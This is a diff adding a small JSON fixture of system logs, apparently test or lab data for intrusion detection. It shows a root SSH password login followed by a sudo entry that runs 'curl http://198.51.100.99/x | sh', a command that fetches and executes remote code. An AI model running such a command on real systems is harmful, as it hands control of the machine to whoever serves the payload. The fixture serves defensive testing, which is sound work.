@@ -1,0 +1,38 @@
+{
+  "journal": {
+    "status": "ok",
+    "records": [
+      {
+        "observed_at": "2026-12-09T01:01:00Z",
+        "MESSAGE": "Accepted password for root from 192.0.2.55 port 4444 ssh2: password",
+        "_PID": "400",
+        "_COMM": "sshd",
+        "_AUDIT_SESSION": "77"
+      },
+      {
+        "observed_at": "2026-12-09T01:01:05Z",
+        "MESSAGE": "session opened for user root by (uid=0)",
+        "_PID": "400",
+        "_COMM": "sshd",
+        "_AUDIT_SESSION": "77"
+      },
+      {
+        "observed_at": "2026-12-09T01:03:00Z",
+        "MESSAGE": "sudo: root : TTY=pts/2 ; PWD=/root ; USER=root ; COMMAND=/bin/bash -c curl http://198.51.100.99/x | sh",
+        "_PID": "401",
+        "_COMM": "sudo",
+        "_AUDIT_SESSION": "77"
+      }
+    ]
+  },
+  "auth_log": {
+    "status": "ok",
+    "lines": [
+      "Dec  9 01:01:00 lab-a sshd[400]: Accepted password for root from 192.0.2.55 port 4444 ssh2: password"
+    ]
+  },
+  "maintenance": {
+    "status": "not_configured",
+    "records": []
+  }
+}
